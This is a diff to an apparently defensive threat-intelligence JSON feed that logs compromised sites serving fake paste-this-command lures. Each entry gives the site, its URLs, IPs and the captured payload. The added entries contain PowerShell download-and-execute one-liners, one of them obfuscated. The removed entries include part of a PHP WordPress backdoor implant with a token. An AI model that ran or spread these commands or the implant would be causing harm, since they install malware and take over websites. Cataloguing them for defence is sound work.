@@ -1,5 +1,104 @@
 [
   {
+    "UrlDomain": "umraniyetasimacilik.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "172.67.170.26"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdzlw5i03hr0oml2w57zh42",
+    "ScannedAt": "2026-12-08T00:54:55.312000+00:00"
+  },
+  {
+    "UrlDomain": "fethiyebilgisayar.net",
+    "DeliveryUrl": [
+      "cloudfire.lat"
+    ],
+    "PayloadUrl": [
+      "https://cloudfire.lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8"
+    ],
+    "IP": [
+      "141.98.114.4"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://cloudfire[.]lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloudfire.lat/1neCrArDew_msVnJ=38e0ec7b8d8607a8"
+    ],
+    "ReportId": "cmxdzkcs603gw0oml2h9msy1e",
+    "ScannedAt": "2026-12-08T00:53:43.535000+00:00"
+  },
+  {
+    "UrlDomain": "www.kittymother.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "162.215.117.226"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxdzk99h03gf0oml0sy681c3",
+    "ScannedAt": "2026-12-08T00:53:38.973000+00:00"
+  },
+  {
+    "UrlDomain": "searchby.app",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/f1be91a6fe5d90c2"
+    ],
+    "IP": [
+      "91.200.32.20"
+    ],
+    "Related": [],
+    "Payload": "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/f1be91a6fe5d90c2"
+    ],
+    "ReportId": "cmxdzk0g003fj0omlppnt0ez5",
+    "ScannedAt": "2026-12-08T00:53:27.392000+00:00"
+  },
+  {
+    "UrlDomain": "pelvibiz.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "160.153.0.159"
+    ],
+    "Related": [],
+    "Payload": "powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb[.]com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxdzjkxn03f30omluh1wievb",
+    "ScannedAt": "2026-12-08T00:53:07.435000+00:00"
+  },
+  {
     "UrlDomain": "korgan-nakliyat.com.tr",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -1620,40 +1719,5 @@
     ],
     "ReportId": "cmx6ypwnr0dkc0oml6lass6cj",
     "ScannedAt": "2026-12-03T02:55:39.751000+00:00"
-  },
-  {
-    "UrlDomain": "essencials.com.br",
-    "DeliveryUrl": [
-      "likingdropout.site",
-      "5ndz10b6.iyog2022oc.org"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "191.6.223.113"
-    ],
-    "Related": [],
-    "Payload": "$tok='av-DbTVZit0arD1hYKONOJCRMSo1XonOXWxlsaYFC2A';$id='e1c24e7f94a4dea5';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx6uj8pb0dgo0omlhyvrxu9n",
-    "ScannedAt": "2026-12-03T00:58:30.300000+00:00"
-  },
-  {
-    "UrlDomain": "theindiawire.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/z56eN_xVVfGrxdn6=35bfd803957cf1df"
-    ],
-    "IP": [
-      "93.127.179.220"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/z56eN_xVVfGrxdn6=35bfd803957cf1df"
-    ],
-    "ReportId": "cmx6ue3na0dfo0omlxg47ig2w",
-    "ScannedAt": "2026-12-03T00:54:30.447000+00:00"
   }
 ]
